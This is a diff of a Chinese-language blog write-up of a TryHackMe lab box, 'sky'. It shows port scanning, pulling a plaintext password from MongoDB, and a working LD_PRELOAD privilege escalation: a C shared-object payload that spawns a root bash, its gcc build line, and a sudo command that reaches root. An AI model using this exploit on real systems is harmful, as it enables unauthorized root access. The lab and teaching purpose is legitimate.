-[~] The config file is expected to be at "/root/.rustscan.toml"
-[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers
-[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. 
-|S-chain|-&#x3C;>-127.0.0.1:1080-&#x3C;>&#x3C;>-127.0.0.1:27017-&#x3C;>&#x3C;>-OK
-Open 127.0.0.1:27017
-[~] Starting Script(s)
-[~] Starting Nmap 7.80 ( https://nmap.org ) at 2024-11-16 21:50 HKT
-Initiating SYN Stealth Scan at 21:50
-Scanning localhost (127.0.0.1) [1 port]
-Completed SYN Stealth Scan at 21:50, 0.02s elapsed (1 total ports)
-Nmap scan report for localhost (127.0.0.1)
-Host is up, received localhost-response (0.000065s latency).
-Scanned at 2024-11-16 21:50:45 HKT for 0s
-
-PORT      STATE  SERVICE REASON
-27017/tcp closed mongod  reset ttl 64
-
-Read data files from: /usr/bin/../share/nmap
-Nmap done: 1 IP address (1 host up) scanned in 0.09 seconds
-           Raw packets sent: 1 (44B) | Rcvd: 2 (84B)
-
-</code></pre>
-<pre><code>$ mongo --port 27017
-MongoDB shell version v4.4.6
-connecting to: mongodb://127.0.0.1:27017/?compressors=disabled&#x26;gssapiServiceName=mongodb
-Implicit session: session { "id" : UUID("65039ed9-60ef-4a2c-a5d3-9271c3de8923") }
-MongoDB server version: 4.4.6
-
-</code></pre>
-<pre><code>MongoDB server version: 4.4.6
-show databases;
-admin   0.000GB
-backup  0.000GB
-config  0.000GB
-local   0.000GB
-use backup;
-switched to db backup
-show tables;
-collection
-user
-select * from user;
-uncaught exception: SyntaxError: unexpected token: identifier :
-@(shell):1:14
-show collections
-collection
-user
-db.user.find()
-{ "_id" : ObjectId("60ae2661203d21857b184a76"), "Month" : "Feb", "Profit" : "25000" }
-{ "_id" : ObjectId("60ae2677203d21857b184a77"), "Month" : "March", "Profit" : "5000" }
-{ "_id" : ObjectId("60ae2690203d21857b184a78"), "Name" : "webdeveloper", "Pass" : "BahamasChapp123!@#" }
-{ "_id" : ObjectId("60ae26bf203d21857b184a79"), "Name" : "Rohit", "EndDate" : "December" }
-{ "_id" : ObjectId("60ae26d2203d21857b184a7a"), "Name" : "Rohit", "Salary" : "30000" }
-
-</code></pre>
-<pre><code>webdeveloper@sky:/$ whoami
-whoami
-webdeveloper
-
-</code></pre>
-<pre><code>webdeveloper
-webdeveloper@sky:/$ sudo -l
-sudo -l
-Matching Defaults entries for webdeveloper on sky:
-    env_reset, mail_badpass,
-    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,
-    env_keep+=LD_PRELOAD
-
-User webdeveloper may run the following commands on sky:
-    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility
-</code></pre>
-<h2 id="rootshell">rootshell<a class="heading-anchor" aria-label="定位到此小节" href="#rootshell">#</a></h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>root@HACK ~# proxychains rustscan -a 127.0.0.1 -p 27017</span></span>
+<span class="line"><span>ProxyChains-3.1 (http://proxychains.sf.net)</span></span>
+<span class="line"><span>.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.</span></span>
+<span class="line"><span>| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |</span></span>
+<span class="line"><span>| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |</span></span>
+<span class="line"><span>`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'</span></span>
+<span class="line"><span>The Modern Day Port Scanner.</span></span>
+<span class="line"><span>________________________________________</span></span>
+<span class="line"><span>: http://discord.skerritt.blog         :</span></span>
+<span class="line"><span>: https://github.com/RustScan/RustScan :</span></span>
+<span class="line"><span> --------------------------------------</span></span>
+<span class="line"><span>Scanning ports: The virtual equivalent of knocking on doors.</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>[~] The config file is expected to be at "/root/.rustscan.toml"</span></span>
+<span class="line"><span>[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers</span></span>
+<span class="line"><span>[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. </span></span>
+<span class="line"><span>|S-chain|-&#x3C;>-127.0.0.1:1080-&#x3C;>&#x3C;>-127.0.0.1:27017-&#x3C;>&#x3C;>-OK</span></span>
+<span class="line"><span>Open 127.0.0.1:27017</span></span>
+<span class="line"><span>[~] Starting Script(s)</span></span>
+<span class="line"><span>[~] Starting Nmap 7.80 ( https://nmap.org ) at 2024-11-16 21:50 HKT</span></span>
+<span class="line"><span>Initiating SYN Stealth Scan at 21:50</span></span>
+<span class="line"><span>Scanning localhost (127.0.0.1) [1 port]</span></span>
+<span class="line"><span>Completed SYN Stealth Scan at 21:50, 0.02s elapsed (1 total ports)</span></span>
+<span class="line"><span>Nmap scan report for localhost (127.0.0.1)</span></span>
+<span class="line"><span>Host is up, received localhost-response (0.000065s latency).</span></span>
+<span class="line"><span>Scanned at 2024-11-16 21:50:45 HKT for 0s</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>PORT      STATE  SERVICE REASON</span></span>
+<span class="line"><span>27017/tcp closed mongod  reset ttl 64</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Read data files from: /usr/bin/../share/nmap</span></span>
+<span class="line"><span>Nmap done: 1 IP address (1 host up) scanned in 0.09 seconds</span></span>
+<span class="line"><span>           Raw packets sent: 1 (44B) | Rcvd: 2 (84B)</span></span>
+<span class="line"><span></span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>$ mongo --port 27017</span></span>
+<span class="line"><span>MongoDB shell version v4.4.6</span></span>
+<span class="line"><span>connecting to: mongodb://127.0.0.1:27017/?compressors=disabled&#x26;gssapiServiceName=mongodb</span></span>
+<span class="line"><span>Implicit session: session { "id" : UUID("65039ed9-60ef-4a2c-a5d3-9271c3de8923") }</span></span>
+<span class="line"><span>MongoDB server version: 4.4.6</span></span>
+<span class="line"><span></span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>MongoDB server version: 4.4.6</span></span>
+<span class="line"><span>show databases;</span></span>
+<span class="line"><span>admin   0.000GB</span></span>
+<span class="line"><span>backup  0.000GB</span></span>
+<span class="line"><span>config  0.000GB</span></span>
+<span class="line"><span>local   0.000GB</span></span>
+<span class="line"><span>use backup;</span></span>
+<span class="line"><span>switched to db backup</span></span>
+<span class="line"><span>show tables;</span></span>
+<span class="line"><span>collection</span></span>
+<span class="line"><span>user</span></span>
+<span class="line"><span>select * from user;</span></span>
+<span class="line"><span>uncaught exception: SyntaxError: unexpected token: identifier :</span></span>
+<span class="line"><span>@(shell):1:14</span></span>
+<span class="line"><span>show collections</span></span>
+<span class="line"><span>collection</span></span>
+<span class="line"><span>user</span></span>
+<span class="line"><span>db.user.find()</span></span>
+<span class="line"><span>{ "_id" : ObjectId("60ae2661203d21857b184a76"), "Month" : "Feb", "Profit" : "25000" }</span></span>
+<span class="line"><span>{ "_id" : ObjectId("60ae2677203d21857b184a77"), "Month" : "March", "Profit" : "5000" }</span></span>
+<span class="line"><span>{ "_id" : ObjectId("60ae2690203d21857b184a78"), "Name" : "webdeveloper", "Pass" : "BahamasChapp123!@#" }</span></span>
+<span class="line"><span>{ "_id" : ObjectId("60ae26bf203d21857b184a79"), "Name" : "Rohit", "EndDate" : "December" }</span></span>
+<span class="line"><span>{ "_id" : ObjectId("60ae26d2203d21857b184a7a"), "Name" : "Rohit", "Salary" : "30000" }</span></span>
+<span class="line"><span></span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>webdeveloper@sky:/$ whoami</span></span>
+<span class="line"><span>whoami</span></span>
+<span class="line"><span>webdeveloper</span></span>
+<span class="line"><span></span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>webdeveloper</span></span>
+<span class="line"><span>webdeveloper@sky:/$ sudo -l</span></span>
+<span class="line"><span>sudo -l</span></span>
+<span class="line"><span>Matching Defaults entries for webdeveloper on sky:</span></span>
+<span class="line"><span>    env_reset, mail_badpass,</span></span>
+<span class="line"><span>    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,</span></span>
+<span class="line"><span>    env_keep+=LD_PRELOAD</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>User webdeveloper may run the following commands on sky:</span></span>
+<span class="line"><span>    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility</span></span></code></pre>
+<h2 id="rootshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#rootshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>rootshell</h2>
 <p><a href="https://whitecr0wz.github.io/posts/LD_PRELOAD/" target="_blank" rel="noopener noreferrer">https://whitecr0wz.github.io/posts/LD_PRELOAD/</a></p>
-<pre><code>webdeveloper@sky:~$ sudo -l
-sudo -l
-Matching Defaults entries for webdeveloper on sky:
-    env_reset, mail_badpass,
-    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,
-    env_keep+=LD_PRELOAD
-
-User webdeveloper may run the following commands on sky:
-    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility
-webdeveloper@sky:~$ file /usr/bin/sky_backup_utility
-file /usr/bin/sky_backup_utility
-/usr/bin/sky_backup_utility: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=e1edd422e86d9c4cdb136d11a2dfbda966aa326d, for GNU/Linux 3.2.0, not stripped
-webdeveloper@sky:~$ strings /usr/bin/sky_backup_utility
-strings /usr/bin/sky_backup_utility
-/lib64/ld-linux-x86-64.so.2
-puts
-printf
-system
-__cxa_finalize
-__libc_start_main
-libc.so.6
-GLIBC_2.2.5
-_ITM_deregisterTMCloneTable
-__gmon_start__
-_ITM_registerTMCloneTable
-u/UH
-[]A\A]A^A_
-Sky Backup Utility
-Now attempting to backup Sky
-tar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*
-Backup failed!
-Check your permissions!
-Backup successful!
-;*3$"
-GCC: (Debian 10.2.1-6) 10.2.1 20210110
-crtstuff.c
-deregister_tm_clones
-__do_global_dtors_aux
-completed.0
-__do_global_dtors_aux_fini_array_entry
-frame_dummy
-__frame_dummy_init_array_entry
-sky.c
-__FRAME_END__
-__init_array_end
-_DYNAMIC
-__init_array_start
-__GNU_EH_FRAME_HDR
-_GLOBAL_OFFSET_TABLE_
-__libc_csu_fini
-_ITM_deregisterTMCloneTable
-puts@GLIBC_2.2.5
-_edata
-system@GLIBC_2.2.5
-printf@GLIBC_2.2.5
-__libc_start_main@GLIBC_2.2.5
-__data_start
-__gmon_start__
-__dso_handle
-_IO_stdin_used
-__libc_csu_init
-__bss_start
-main
-__TMC_END__
-_ITM_registerTMCloneTable
-__cxa_finalize@GLIBC_2.2.5
-.symtab
-.strtab
-.shstrtab
-.interp
-.note.gnu.build-id
-.note.ABI-tag
-.gnu.hash
-.dynsym
-.dynstr
-.gnu.version
-.gnu.version_r
-.rela.dyn
-.rela.plt
-.init
-.plt.got
-.text
-.fini
-.rodata
-.eh_frame_hdr
-.eh_frame
-.init_array
-.fini_array
-.dynamic
-.got.plt
-.data
-.bss
-.comment
-
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>webdeveloper@sky:~$ sudo -l</span></span>
+<span class="line"><span>sudo -l</span></span>
+<span class="line"><span>Matching Defaults entries for webdeveloper on sky:</span></span>
+<span class="line"><span>    env_reset, mail_badpass,</span></span>
+<span class="line"><span>    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,</span></span>
+<span class="line"><span>    env_keep+=LD_PRELOAD</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>User webdeveloper may run the following commands on sky:</span></span>
+<span class="line"><span>    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>webdeveloper@sky:~$ file /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>file /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>/usr/bin/sky_backup_utility: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=e1edd422e86d9c4cdb136d11a2dfbda966aa326d, for GNU/Linux 3.2.0, not stripped</span></span>
+<span class="line"><span>webdeveloper@sky:~$ strings /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>strings /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>/lib64/ld-linux-x86-64.so.2</span></span>
+<span class="line"><span>puts</span></span>
+<span class="line"><span>printf</span></span>
+<span class="line"><span>system</span></span>
+<span class="line"><span>__cxa_finalize</span></span>
+<span class="line"><span>__libc_start_main</span></span>
+<span class="line"><span>libc.so.6</span></span>
+<span class="line"><span>GLIBC_2.2.5</span></span>
+<span class="line"><span>_ITM_deregisterTMCloneTable</span></span>
+<span class="line"><span>__gmon_start__</span></span>
+<span class="line"><span>_ITM_registerTMCloneTable</span></span>
+<span class="line"><span>u/UH</span></span>
+<span class="line"><span>[]A\A]A^A_</span></span>
+<span class="line"><span>Sky Backup Utility</span></span>
+<span class="line"><span>Now attempting to backup Sky</span></span>
+<span class="line"><span>tar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*</span></span>
+<span class="line"><span>Backup failed!</span></span>
+<span class="line"><span>Check your permissions!</span></span>
+<span class="line"><span>Backup successful!</span></span>
+<span class="line"><span>;*3$"</span></span>
+<span class="line"><span>GCC: (Debian 10.2.1-6) 10.2.1 20210110</span></span>
+<span class="line"><span>crtstuff.c</span></span>
+<span class="line"><span>deregister_tm_clones</span></span>
+<span class="line"><span>__do_global_dtors_aux</span></span>
+<span class="line"><span>completed.0</span></span>
+<span class="line"><span>__do_global_dtors_aux_fini_array_entry</span></span>
+<span class="line"><span>frame_dummy</span></span>
+<span class="line"><span>__frame_dummy_init_array_entry</span></span>
+<span class="line"><span>sky.c</span></span>
+<span class="line"><span>__FRAME_END__</span></span>
+<span class="line"><span>__init_array_end</span></span>
+<span class="line"><span>_DYNAMIC</span></span>
+<span class="line"><span>__init_array_start</span></span>
+<span class="line"><span>__GNU_EH_FRAME_HDR</span></span>
+<span class="line"><span>_GLOBAL_OFFSET_TABLE_</span></span>
+<span class="line"><span>__libc_csu_fini</span></span>
+<span class="line"><span>_ITM_deregisterTMCloneTable</span></span>
+<span class="line"><span>puts@GLIBC_2.2.5</span></span>
+<span class="line"><span>_edata</span></span>
+<span class="line"><span>system@GLIBC_2.2.5</span></span>
+<span class="line"><span>printf@GLIBC_2.2.5</span></span>
+<span class="line"><span>__libc_start_main@GLIBC_2.2.5</span></span>
+<span class="line"><span>__data_start</span></span>
+<span class="line"><span>__gmon_start__</span></span>
+<span class="line"><span>__dso_handle</span></span>
+<span class="line"><span>_IO_stdin_used</span></span>
+<span class="line"><span>__libc_csu_init</span></span>
+<span class="line"><span>__bss_start</span></span>
+<span class="line"><span>main</span></span>
+<span class="line"><span>__TMC_END__</span></span>
+<span class="line"><span>_ITM_registerTMCloneTable</span></span>
+<span class="line"><span>__cxa_finalize@GLIBC_2.2.5</span></span>
+<span class="line"><span>.symtab</span></span>
+<span class="line"><span>.strtab</span></span>
+<span class="line"><span>.shstrtab</span></span>
+<span class="line"><span>.interp</span></span>
+<span class="line"><span>.note.gnu.build-id</span></span>
+<span class="line"><span>.note.ABI-tag</span></span>
+<span class="line"><span>.gnu.hash</span></span>
+<span class="line"><span>.dynsym</span></span>
+<span class="line"><span>.dynstr</span></span>
+<span class="line"><span>.gnu.version</span></span>
+<span class="line"><span>.gnu.version_r</span></span>
+<span class="line"><span>.rela.dyn</span></span>
+<span class="line"><span>.rela.plt</span></span>
+<span class="line"><span>.init</span></span>
+<span class="line"><span>.plt.got</span></span>
+<span class="line"><span>.text</span></span>
+<span class="line"><span>.fini</span></span>
+<span class="line"><span>.rodata</span></span>
+<span class="line"><span>.eh_frame_hdr</span></span>
+<span class="line"><span>.eh_frame</span></span>
+<span class="line"><span>.init_array</span></span>
+<span class="line"><span>.fini_array</span></span>
+<span class="line"><span>.dynamic</span></span>
+<span class="line"><span>.got.plt</span></span>
+<span class="line"><span>.data</span></span>
+<span class="line"><span>.bss</span></span>
+<span class="line"><span>.comment</span></span>
+<span class="line"><span></span></span></code></pre>
 <p><code>tar``/var/www/html/``/root/.backup/</code></p>
-<pre><code>#include &#x3C;stdio.h>
-#include &#x3C;sys/types.h>
-#include &#x3C;stdlib.h>
-
-void _init() {
-unsetenv("LD_PRELOAD");
-setgid(0);
-setuid(0);
-system("/bin/bash");
-}
-</code></pre>
-<pre><code>gcc exploit.c -o exploit -fPIC -shared -nostartfiles -w
-</code></pre>
-<pre><code>sudo LD_PRELOAD=/tmp/exploit /usr/bin/sky_backup_utility
-root@sky:/tmp# whoami;hostname;id;ip a
-root
-sky
-uid=0(root) gid=0(root) groups=0(root)
-</code></pre>
-<h2 id="知识点回顾">知识点回顾<a class="heading-anchor" aria-label="定位到此小节" href="#知识点回顾">#</a></h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>#include &#x3C;stdio.h></span></span>
+<span class="line"><span>#include &#x3C;sys/types.h></span></span>
+<span class="line"><span>#include &#x3C;stdlib.h></span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>void _init() {</span></span>
+<span class="line"><span>unsetenv("LD_PRELOAD");</span></span>
+<span class="line"><span>setgid(0);</span></span>
+<span class="line"><span>setuid(0);</span></span>
+<span class="line"><span>system("/bin/bash");</span></span>
+<span class="line"><span>}</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>gcc exploit.c -o exploit -fPIC -shared -nostartfiles -w</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>sudo LD_PRELOAD=/tmp/exploit /usr/bin/sky_backup_utility</span></span>
+<span class="line"><span>root@sky:/tmp# whoami;hostname;id;ip a</span></span>
+<span class="line"><span>root</span></span>
+<span class="line"><span>sky</span></span>
+<span class="line"><span>uid=0(root) gid=0(root) groups=0(root)</span></span></code></pre>
+<h2 id="知识点回顾"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#知识点回顾"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>知识点回顾</h2>
 <ol>
 <li>任意文件上传</li>
 <li>通过 MongoDB 数据库中的明文加密进行权限提升<code>backup</code></li>
 <li>通过滥用环境变量进行权限提升<code>LD_PRELOAD</code></li>
 </ol>
-<h2 id="总结">总结<a class="heading-anchor" aria-label="定位到此小节" href="#总结">#</a></h2><!----></article> <!--[0--><div class="mt-12 flex flex-wrap items-center gap-x-3.5 gap-y-1.5 text-[12px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>靶场</a><a href="/tags/thm/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-10 grid gap-6 border-t border-hairline pt-7 sm:grid-cols-2"><!--[0--><a href="/posts/2024/relevant/" class="group space-y-1"><div class="text-[11.5px] text-ink-2">‹ 上一篇</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">relevant-thm</p></a><!--]--> <!--[0--><a href="/posts/2024/tomghost/" class="group space-y-1 text-left sm:text-right"><div class="text-[11.5px] text-ink-2">下一篇 ›</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">tomghost</p></a><!--]--></nav> <!--[-1--><!--]--><!----> <!----><!--[0--><aside aria-label="目录" class="fixed top-24 right-8 hidden w-48 opacity-45 transition-opacity duration-200 hover:opacity-100 xl:block"><div class="max-h-[calc(100vh-10rem)] overflow-y-auto"><ul class="space-y-1.5 text-[11.5px] leading-snug"><!--[--><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#cms识别" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">cms识别</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#反向代理" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">反向代理</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----></div><!--]--><!----></main> <footer class="mt-20 pb-20"><div class="ia-sheet"><div class="flex flex-wrap items-center justify-between gap-3 text-[11.5px] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">RSS</a></div> <span class="text-[11px] text-fade tabular-nums">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar"><div class="ia-sheet flex h-11 items-center justify-between gap-3"><div class="min-w-0 truncate text-[11.5px] text-ink-2 tabular-nums"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-2"><!--[-1--><!--]--> <button type="button" class="ia-key" aria-label="打开检索面板"><span>⌘K</span> <span class="hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
+<h2 id="总结"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#总结"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>总结</h2><!----></article> <!--[0--><div class="font-ui mt-14 flex flex-wrap items-center gap-x-4 gap-y-1.5 text-[12.5px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>靶场</a><a href="/tags/thm/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-14 grid gap-7 pt-2 sm:grid-cols-2"><!--[0--><a href="/posts/2024/relevant/" class="group space-y-1.5"><div class="font-ui text-[12px] text-ink-2">‹ 上一篇</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">relevant-thm</p></a><!--]--> <!--[0--><a href="/posts/2024/tomghost/" class="group space-y-1.5 text-left sm:text-right"><div class="font-ui text-[12px] text-ink-2">下一篇 ›</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">tomghost</p></a><!--]--></nav> <!----><!--[-1--><!--]--><!----> <!--[0--><aside aria-label="目录" class="font-ui fixed top-24 right-8 hidden w-52 opacity-80 transition-opacity duration-160 focus-within:opacity-100 hover:opacity-100 xl:block"><div class="ia-scroll-mask max-h-[calc(100vh-10rem)] overflow-y-auto pr-1 pb-5"><ul class="space-y-1.5 text-[12px] leading-[1.45]"><!--[--><li class="relative pl-3"><!--[-1--><!--]--> <a href="#题目描述" data-toc-id="题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#基本信息" data-toc-id="基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#信息搜集" data-toc-id="信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#端口扫描" data-toc-id="端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#路径枚举" data-toc-id="路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#cms识别" data-toc-id="cms识别" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">cms识别</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞发现" data-toc-id="漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞利用" data-toc-id="漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#webshell" data-toc-id="webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#usershell" data-toc-id="usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#反向代理" data-toc-id="反向代理" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">反向代理</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#rootshell" data-toc-id="rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#知识点回顾" data-toc-id="知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#总结" data-toc-id="总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----><!----></div><!--]--><!----></main> <footer class="mt-24 pb-[calc(5rem+env(safe-area-inset-bottom))]"><div class="ia-sheet"><div class="font-ui flex flex-wrap items-center justify-between gap-3 text-[12px] leading-[1.5] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">X</a> <span 